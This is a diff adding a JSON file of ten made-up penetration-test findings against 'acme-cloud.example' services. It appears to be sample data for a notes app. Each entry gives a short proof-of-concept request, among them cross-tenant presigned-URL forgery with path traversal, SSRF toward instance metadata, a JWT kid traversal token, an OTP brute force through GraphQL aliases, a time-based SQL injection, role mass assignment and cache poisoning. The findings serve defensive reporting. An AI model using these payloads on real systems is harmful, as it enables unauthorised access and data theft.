@@ -1,0 +1,286 @@
+[
+  {
+    "collection" : "Pentest & CVE Findings",
+    "fields" : {
+      "CVSS Score" : 9.3000000000000007,
+      "CWE Tags" : [
+        "CWE-639 IDOR",
+        "CWE-287 Auth"
+      ],
+      "Finding Title" : "PENT-001: Cross-Tenant S3 Presigned URL Forgery",
+      "PoC Reproduction Payload" : "curl -i -sS -X POST \"https:\/\/exports.acme-cloud.example\/v1\/presign\/export\" \\\n  -H \"Authorization: Bearer curio_canary_tok_8841_roe\" \\\n  -H \"X-Forwarded-Tenant: org_victim_0042\" \\\n  -H \"Content-Type: application\/json\" \\\n  -d '{\"bucket\":\"s3-tenant-exports-prod\",\"key\":\"..\/org_0042\/q4-payroll.parquet\"}'",
+      "Remediation Status" : "Confirmed",
+      "Reported Date" : "2026-11-29T12:00:00Z",
+      "Scoped Target" : [
+        {
+          "shortID" : "ADT54G",
+          "title" : "s3-tenant-exports-prod (AWS S3)"
+        }
+      ],
+      "Service Icon" : "s05_logo_aws.jpg",
+      "Severity" : "Critical",
+      "SLA Countdown" : "9d to SLA"
+    },
+    "pinned" : true,
+    "shortID" : "PNT001",
+    "title" : "PENT-001: Cross-Tenant S3 Presigned URL Forgery",
+    "updatedAt" : "2026-12-04T15:54:00Z",
+    "url" : "curio:\/\/document?id=PNT001",
+    "uuid" : "B9FEA751-A8F9-4E2D-972B-645CEE883539"
+  },
+  {
+    "collection" : "Pentest & CVE Findings",
+    "fields" : {
+      "CVSS Score" : 9.0999999999999996,
+      "CWE Tags" : [
+        "CWE-639 IDOR",
+        "CWE-200 Exposure"
+      ],
+      "Finding Title" : "PENT-002: Broken Object-Level Auth in \/v2\/invoices",
+      "PoC Reproduction Payload" : "GET \/v2\/invoices\/inv_prod_90812\/pdf HTTP\/1.1\nHost: billing-api.acme-cloud.example\nAuthorization: Bearer curio_lowpriv_member_4410\nAccept: application\/pdf",
+      "Remediation Status" : "Reported",
+      "Reported Date" : "2026-11-27T12:00:00Z",
+      "Scoped Target" : [
+        {
+          "shortID" : "AUKD7M",
+          "title" : "billing-api.acme.example (\/v2\/invoices)"
+        }
+      ],
+      "Service Icon" : "s05_logo_stripe.jpg",
+      "Severity" : "Critical",
+      "SLA Countdown" : "7d to SLA"
+    },
+    "pinned" : false,
+    "shortID" : "PNT002",
+    "title" : "PENT-002: Broken Object-Level Auth in \/v2\/invoices",
+    "updatedAt" : "2026-12-04T15:53:00Z",
+    "url" : "curio:\/\/document?id=PNT002",
+    "uuid" : "33832AF6-90D9-4484-AC9F-D32ACDBBEEE7"
+  },
+  {
+    "collection" : "Pentest & CVE Findings",
+    "fields" : {
+      "CVSS Score" : 8.5999999999999996,
+      "CWE Tags" : [
+        "CWE-918 SSRF"
+      ],
+      "Finding Title" : "PENT-003: SSRF via Webhook 307 Redirect Chain",
+      "PoC Reproduction Payload" : "POST \/v1\/deliveries\/test HTTP\/1.1\nHost: webhooks.acme-cloud.example\nContent-Type: application\/json\n\n{\"callback_url\":\"https:\/\/redir.roe-test.invalid\/307-imds-v1\"}",
+      "Remediation Status" : "Confirmed",
+      "Reported Date" : "2026-11-22T12:00:00Z",
+      "Scoped Target" : [
+        {
+          "shortID" : "J3AD2V",
+          "title" : "webhooks-egress.acme.example"
+        }
+      ],
+      "Service Icon" : "s05_logo_cloudflare.jpg",
+      "Severity" : "High",
+      "SLA Countdown" : "18d to SLA"
+    },
+    "pinned" : false,
+    "shortID" : "PNT003",
+    "title" : "PENT-003: SSRF via Webhook 307 Redirect Chain",
+    "updatedAt" : "2026-12-04T15:52:00Z",
+    "url" : "curio:\/\/document?id=PNT003",
+    "uuid" : "B5B3D10E-597A-4E94-BD19-FEBCF09F324E"
+  },
+  {
+    "collection" : "Pentest & CVE Findings",
+    "fields" : {
+      "CVSS Score" : 9,
+      "CWE Tags" : [
+        "CWE-287 Auth"
+      ],
+      "Finding Title" : "PENT-004: JWT alg\/kid Key Confusion on OIDC Callback",
+      "PoC Reproduction Payload" : "POST \/oauth\/token\/introspect HTTP\/1.1\nHost: sso.acme-cloud.example\nContent-Type: application\/x-www-form-urlencoded\n\ntoken=eyJhbGciOiJIUzI1NiIsImtpZCI6Ii4uLy4uL2Rldi9udWxsIn0.e30.sig",
+      "Remediation Status" : "Retest Pending",
+      "Reported Date" : "2026-11-26T12:00:00Z",
+      "Scoped Target" : [
+        {
+          "shortID" : "RK4J4W",
+          "title" : "sso-oidc.acme.example"
+        }
+      ],
+      "Service Icon" : "s05_logo_auth0.jpg",
+      "Severity" : "Critical",
+      "SLA Countdown" : "6d to SLA"
+    },
+    "pinned" : false,
+    "shortID" : "PNT004",
+    "title" : "PENT-004: JWT alg\/kid Key Confusion on OIDC Callback",
+    "updatedAt" : "2026-12-04T15:51:00Z",
+    "url" : "curio:\/\/document?id=PNT004",
+    "uuid" : "7EC24785-B2D7-4F0F-A7E1-6D400BB940CA"
+  },
+  {
+    "collection" : "Pentest & CVE Findings",
+    "fields" : {
+      "CVSS Score" : 7.7999999999999998,
+      "CWE Tags" : [
+        "CWE-770 Rate Limit",
+        "CWE-287 Auth"
+      ],
+      "Finding Title" : "PENT-005: GraphQL Batch Alias OTP Rate-Limit Bypass",
+      "PoC Reproduction Payload" : "POST \/graphql HTTP\/1.1\nHost: api.acme-cloud.example\nContent-Type: application\/json\n\n{\"query\":\"mutation { a1:verifyOTP(code:\"0001\") a2:verifyOTP(code:\"0002\") }\"}",
+      "Remediation Status" : "Reported",
+      "Reported Date" : "2026-11-24T12:00:00Z",
+      "Scoped Target" : [
+        {
+          "shortID" : "DGJB83",
+          "title" : "graphql-gateway.acme.example"
+        }
+      ],
+      "Service Icon" : "s05_logo_graphql.jpg",
+      "Severity" : "High",
+      "SLA Countdown" : "20d to SLA"
+    },
+    "pinned" : false,
+    "shortID" : "PNT005",
+    "title" : "PENT-005: GraphQL Batch Alias OTP Rate-Limit Bypass",
+    "updatedAt" : "2026-12-04T15:50:00Z",
+    "url" : "curio:\/\/document?id=PNT005",
+    "uuid" : "2F1DF200-DE97-4DC1-A35E-D91E42F88170"
+  },
+  {
+    "collection" : "Pentest & CVE Findings",
+    "fields" : {
+      "CVSS Score" : 8.1999999999999993,
+      "CWE Tags" : [
+        "CWE-89 SQLi"
+      ],
+      "Finding Title" : "PENT-006: Second-Order SQLi in Audit Sort Clause",
+      "PoC Reproduction Payload" : "GET \/v1\/events?sort=created_at,(SELECT+pg_sleep(2)) HTTP\/1.1\nHost: audit.internal.acme-cloud.example\nAuthorization: Bearer curio_audit_reader_1198",
+      "Remediation Status" : "Remediated",
+      "Reported Date" : "2026-11-18T12:00:00Z",
+      "Scoped Target" : [
+        {
+          "shortID" : "B7J2D8",
+          "title" : "audit-ledger-api.internal"
+        }
+      ],
+      "Service Icon" : "s05_logo_postgresql.jpg",
+      "Severity" : "High",
+      "SLA Countdown" : "14d to SLA"
+    },
+    "pinned" : false,
+    "shortID" : "PNT006",
+    "title" : "PENT-006: Second-Order SQLi in Audit Sort Clause",
+    "updatedAt" : "2026-12-04T15:49:00Z",
+    "url" : "curio:\/\/document?id=PNT006",
+    "uuid" : "43A6365A-8884-41FD-86AC-E9BEAC91AC5E"
+  },
+  {
+    "collection" : "Pentest & CVE Findings",
+    "fields" : {
+      "CVSS Score" : 8.4000000000000004,
+      "CWE Tags" : [
+        "CWE-915 Mass Assign",
+        "CWE-287 Auth"
+      ],
+      "Finding Title" : "PENT-007: Mass Assignment of Billing Admin via PATCH",
+      "PoC Reproduction Payload" : "PATCH \/v1\/members\/self HTTP\/1.1\nHost: api.acme-cloud.example\nContent-Type: application\/json\n\n{\"displayName\":\"SecOps Canary\",\"organizationRole\":\"BILLING_OWNER\"}",
+      "Remediation Status" : "Confirmed",
+      "Reported Date" : "2026-11-28T12:00:00Z",
+      "Scoped Target" : [
+        {
+          "shortID" : "DGJB83",
+          "title" : "graphql-gateway.acme.example"
+        }
+      ],
+      "Service Icon" : "s05_logo_gitlab.jpg",
+      "Severity" : "High",
+      "SLA Countdown" : "24d to SLA"
+    },
+    "pinned" : false,
+    "shortID" : "PNT007",
+    "title" : "PENT-007: Mass Assignment of Billing Admin via PATCH",
+    "updatedAt" : "2026-12-04T15:48:00Z",
+    "url" : "curio:\/\/document?id=PNT007",
+    "uuid" : "9041B3BF-729E-4589-9F1D-37BC20D39504"
+  },
+  {
+    "collection" : "Pentest & CVE Findings",
+    "fields" : {
+      "CVSS Score" : 6.5,
+      "CWE Tags" : [
+        "CWE-200 Exposure"
+      ],
+      "Finding Title" : "PENT-008: Unauthenticated \/metrics Scrape on Ingress",
+      "PoC Reproduction Payload" : "GET \/metrics HTTP\/1.1\nHost: webhooks.acme-cloud.example\nX-Real-IP: 127.0.0.1",
+      "Remediation Status" : "Retest Pending",
+      "Reported Date" : "2026-11-20T12:00:00Z",
+      "Scoped Target" : [
+        {
+          "shortID" : "J3AD2V",
+          "title" : "webhooks-egress.acme.example"
+        }
+      ],
+      "Service Icon" : "s05_logo_prometheus.jpg",
+      "Severity" : "Medium",
+      "SLA Countdown" : "16d to SLA"
+    },
+    "pinned" : false,
+    "shortID" : "PNT008",
+    "title" : "PENT-008: Unauthenticated \/metrics Scrape on Ingress",
+    "updatedAt" : "2026-12-04T15:47:00Z",
+    "url" : "curio:\/\/document?id=PNT008",
+    "uuid" : "AB457EA1-3C5B-4839-8143-F671AF79EFA3"
+  },
+  {
+    "collection" : "Pentest & CVE Findings",
+    "fields" : {
+      "CVSS Score" : 5.9000000000000004,
+      "CWE Tags" : [
+        "CWE-200 Exposure"
+      ],
+      "Finding Title" : "PENT-009: Reverse Proxy Host Header Cache Poisoning",
+      "PoC Reproduction Payload" : "GET \/login?cb=9941 HTTP\/1.1\nHost: sso.acme-cloud.example\nX-Forwarded-Host: canary-cdn.roe-test.invalid",
+      "Remediation Status" : "Reported",
+      "Reported Date" : "2026-11-25T12:00:00Z",
+      "Scoped Target" : [
+        {
+          "shortID" : "RK4J4W",
+          "title" : "sso-oidc.acme.example"
+        }
+      ],
+      "Service Icon" : "s05_logo_nginx.jpg",
+      "Severity" : "Medium",
+      "SLA Countdown" : "21d to SLA"
+    },
+    "pinned" : false,
+    "shortID" : "PNT009",
+    "title" : "PENT-009: Reverse Proxy Host Header Cache Poisoning",
+    "updatedAt" : "2026-12-04T15:46:00Z",
+    "url" : "curio:\/\/document?id=PNT009",
+    "uuid" : "1E000EB0-2E1A-4AA6-B3F6-7FC6D59C9B71"
+  },
+  {
+    "collection" : "Pentest & CVE Findings",
+    "fields" : {
+      "CVSS Score" : 3.7000000000000002,
+      "CWE Tags" : [
+        "CWE-200 Exposure"
+      ],
+      "Finding Title" : "PENT-010: Verbose gRPC Stack Trace on Malformed Frame",
+      "PoC Reproduction Payload" : "POST \/acme.audit.v1.Ledger\/Append HTTP\/2\nHost: audit.internal.acme-cloud.example\nContent-Type: application\/grpc+proto",
+      "Remediation Status" : "Remediated",
+      "Reported Date" : "2026-11-19T12:00:00Z",
+      "Scoped Target" : [
+        {
+          "shortID" : "B7J2D8",
+          "title" : "audit-ledger-api.internal"
+        }
+      ],
+      "Service Icon" : "s05_logo_docker.jpg",
+      "Severity" : "Low",
+      "SLA Countdown" : "15d to SLA"
+    },
+    "pinned" : false,
+    "shortID" : "PNT010",
+    "title" : "PENT-010: Verbose gRPC Stack Trace on Malformed Frame",
+    "updatedAt" : "2026-12-04T15:45:00Z",
+    "url" : "curio:\/\/document?id=PNT010",
+    "uuid" : "FD471CA3-8FD6-4320-B29E-99A1E1A45B0A"
+  }
+]
